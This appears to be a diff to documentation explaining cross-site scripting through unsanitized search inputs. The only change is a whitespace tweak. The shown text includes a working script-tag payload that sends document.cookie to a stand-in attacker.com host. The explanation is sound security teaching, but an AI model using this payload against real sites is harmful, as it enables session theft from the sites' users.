@@ -38,6 +38,7 @@ Whereas these do not:
 If a server does not properly sanitize inputs, a malicious entity can inject JavaScript code that will run when the server renders the input on the page.
 
 It's common for pages to display the search terms entered when displaying results.  If the user entered inputs are not sanitized, the following could occur:
+
 1. an attacker enters `<script>window.open("http://attacker.com?cookie=" + document.cookie)</script>` and clicks *search*.
 1. the script is embedded into the page.
 1. the browser executes the script once the request is submitted and the page attempts to display the entered text.
